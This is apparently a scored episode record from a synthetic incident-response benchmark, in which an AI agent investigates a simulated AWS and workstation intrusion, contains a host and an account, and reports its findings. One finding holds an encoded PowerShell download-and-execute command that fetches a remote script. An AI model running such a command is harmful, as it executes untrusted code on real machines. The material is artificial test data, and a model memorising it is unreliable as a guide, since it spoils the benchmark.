+ "n_steps": 12,
+ "episode_wall_s": 313.29,
+ "first_gold_row_step": 1,
+ "containment": [
+  {
+   "step": 10,
+   "tool": "isolate_host",
+   "arg": "WS1"
+  },
+  {
+   "step": 11,
+   "tool": "disable_account",
+   "arg": "arn:aws:iam::123456789012:user/jdoe"
+  }
+ ],
+ "final": {
+  "action": "answer",
+  "findings": [
+   {
+    "event_time": "2026-01-08T10:00:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:GetSessionToken (us-east-1, mfa_present=True, mfa_value=False)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T10:05:00Z",
+    "host": "WS1",
+    "process_command_line": "powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBsAGUAbQBlAHQAcgB5AC0AcwB5AG4AYwAuAG4AZQB0AC8AcwAnACkA",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:30:00Z",
+    "host": "WS1",
+    "process_command_line": "cmd.exe /c whoami /all",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T11:20:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "iam:AttachUserPolicy (us-east-1, mfa_present=False)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:30:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:AssumeRole (us-east-1, mfa_present=True, mfa_value=False)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   },
+   {
+    "event_time": "2026-01-08T11:40:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "s3:GetObject arn:aws:s3:::acme-financials-prod/q3/file_000.xlsx .. arn:aws:s3:::acme-financials-prod/q3/file_029.xlsx (30 objects)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   }
+  ],
+  "verdict": "malicious"
+ },
+ "score": {
+  "verdict": "malicious",
+  "n_findings": 6,
+  "matched": 2,
+  "k": 2,
+  "recall": 1.0,
+  "matched_strict": 1,
+  "recall_strict": 0.5,
+  "over_trigger": null,
+  "containment_calls": 2,
+  "containment_before_evidence": false,
+  "silent_wrong": false,
+  "silent_wrong_strict": false,
+  "loud": false
+ },
+ "agy_version": "1.5.26",
+ "agy_models_line": "gemini-4-hydrogen-high\tGemini 4 Hydrogen (High)",
+ "agy_models_checked_at": "2026-12-09T10:04:43-0500",
+ "stratum": "testbed-synthetic",
+ "kind": "positive",
+ "level": 16,
+ "attempt": 1,
+ "seed": 20261208,
+ "manifest_sha256": "750ba1c7a8c037f29124cbd8fbf07d633b2706ab280654bd11fff2732ea51ef5",
+ "seq": 321,
+ "started_at": "2026-12-09T10:48:03-0500"
+}
